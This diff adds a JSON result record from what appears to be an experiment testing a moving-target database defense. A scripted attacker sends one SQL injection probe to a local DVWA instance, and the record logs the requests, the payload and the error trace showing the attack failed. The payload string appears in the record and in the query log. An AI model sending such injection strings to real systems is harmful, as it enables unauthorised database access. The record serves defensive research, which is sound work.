@@ -1,0 +1,97 @@
+{
+  "experiment": "dvwa_sqli_scripted_preliminary",
+  "attacker": "scripted",
+  "autonomous_agent": false,
+  "defense_label": "schema_mtd",
+  "run": 1,
+  "target_url": "http://127.0.0.1:4280",
+  "run_started_at_utc": "2026-11-09T04:04:41.655694+00:00",
+  "success": false,
+  "verified_success": false,
+  "attack_attempts": 1,
+  "query_mode": "table-dependent",
+  "referenced_table": "users",
+  "attack_payload": "2' AND EXISTS (SELECT 1 FROM `users`) #",
+  "expected_sample_names_found": 0,
+  "expected_sample_names_total": 1,
+  "table_reference_error": true,
+  "response_evidence_excerpt": "Fatal error :  Uncaught mysqli_sql_exception: Table 'dvwa.users' doesn't exist in /var/www/html/vulnerabilities/sqli/source/low.php:11\nStack trace:\n#0 /var/www/html/vulnerabilities/sqli/source/low.php(11): mysqli_query(Object(mysqli), 'SELECT first_na...')\n#1 /var/www/html/vulnerabilities/sqli/index.php(34): require_once('/var/www/html/v...')\n#2 {main}\n  thrown in /var/www/html/vulnerabilities/sqli/source/low.php on line 11",
+  "outcome_classification": "verified_table_reference_failure",
+  "http_status": 200,
+  "elapsed_seconds": 0.125,
+  "time_to_verified_success_seconds": null,
+  "error": null,
+  "request_events": [
+    {
+      "method": "GET",
+      "path": "/login.php",
+      "started_at_utc": "2026-11-09T04:04:41.655694+00:00",
+      "http_status": 200,
+      "response_bytes": 1342,
+      "response_sha256": "61dd08f08afd2f7c42c0509901d6bb044b4bcaae7826cc29dafea24b74d1cded",
+      "duration_seconds": 0.047
+    },
+    {
+      "method": "POST",
+      "path": "/login.php",
+      "started_at_utc": "2026-11-09T04:04:41.697150+00:00",
+      "form_field_names": [
+        "Login",
+        "password",
+        "user_token",
+        "username"
+      ],
+      "http_status": 200,
+      "response_bytes": 6530,
+      "response_sha256": "fd98911f35d3ca9d4dd789615dc1026b0d5c3ba4e29121dabddd9ca4fffebf92",
+      "duration_seconds": 0.015
+    },
+    {
+      "method": "GET",
+      "path": "/security.php",
+      "started_at_utc": "2026-11-09T04:04:41.720159+00:00",
+      "http_status": 200,
+      "response_bytes": 5188,
+      "response_sha256": "c894e46921a510c68fd4bd344a2b684feb0f0d39ccba05bcaa7cd7e6e0456492",
+      "duration_seconds": 0.016
+    },
+    {
+      "method": "POST",
+      "path": "/security.php",
+      "started_at_utc": "2026-11-09T04:04:41.732149+00:00",
+      "form_field_names": [
+        "seclev_submit",
+        "security",
+        "user_token"
+      ],
+      "http_status": 200,
+      "response_bytes": 5257,
+      "response_sha256": "b798bbcf8fb417fb02b8d6103a172e87344ef8fd639ee5502f7459318ebcb921",
+      "duration_seconds": 0.015
+    },
+    {
+      "method": "GET",
+      "path": "/vulnerabilities/sqli/",
+      "started_at_utc": "2026-11-09T04:04:41.745797+00:00",
+      "http_status": 200,
+      "response_bytes": 4592,
+      "response_sha256": "81cd8d3f7374b62a36d6ee31592c7ff47c2300ae478d7de782bba28708801b06",
+      "duration_seconds": 0.016
+    },
+    {
+      "method": "GET",
+      "path": "/vulnerabilities/sqli/",
+      "started_at_utc": "2026-11-09T04:04:41.756956+00:00",
+      "query_parameters": {
+        "id": "2' AND EXISTS (SELECT 1 FROM `users`) #",
+        "Submit": "Submit"
+      },
+      "http_status": 200,
+      "response_bytes": 461,
+      "response_sha256": "05c5792834f240b826aede03772a6f2651b0d97928ee428e2a1e47a5d4ceec83",
+      "duration_seconds": 0.016
+    }
+  ],
+  "timestamp_utc": "2026-11-09T04:04:41.784606+00:00",
+  "scope_note": "One bounded scripted read-only SQLi request after login; this is not an autonomous LLM-agent experiment. Tautology mode is table-agnostic. Table-dependent mode checks only whether one expected sample row exists through a caller-supplied, allowlisted users table identifier."
+}
